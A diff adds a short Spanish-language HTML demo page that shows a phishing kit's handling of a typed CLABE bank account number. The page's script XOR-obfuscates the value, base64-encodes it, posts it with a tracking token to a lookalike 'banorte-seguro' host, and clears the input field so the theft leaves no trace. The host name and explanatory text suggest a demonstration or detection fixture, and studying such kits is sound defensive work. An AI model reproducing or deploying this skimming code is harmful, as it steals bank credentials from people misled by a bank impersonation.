@@ -1,0 +1,16 @@
+<!doctype html><meta charset="utf-8"><title>Kit que cifra y borra el campo</title>
+<body style="font:16px system-ui;background:#0E1116;color:#E6EDF3;margin:24px">
+<p>La persona escribe la CLABE. Al pulsar «Continuar», el kit la cifra con XOR, la manda y <b>borra el campo en la misma línea</b>
+(para que nadie lo vea después).</p>
+<input id="cc" name="clabe" autocomplete="off" placeholder="CLABE" style="font:inherit;padding:8px;width:340px">
+<button id="go" style="font:inherit;padding:8px 14px">Continuar</button>
+<script>
+  const q = new URLSearchParams(location.search);
+  document.getElementById('go').addEventListener('click', () => {
+    const cc = document.getElementById('cc');
+    const enc = btoa(String.fromCharCode(...[...cc.value].map((c) => c.charCodeAt(0) ^ 0x5a)));
+    fetch(`http://banorte-seguro.example.localhost:${location.port}/api/c?t=${q.get('t')}`, { method: 'POST', body: JSON.stringify({ p: enc }) }).catch(() => {});
+    cc.value = ''; // borra el campo en cuanto llama a fetch
+  });
+</script>
+</body>
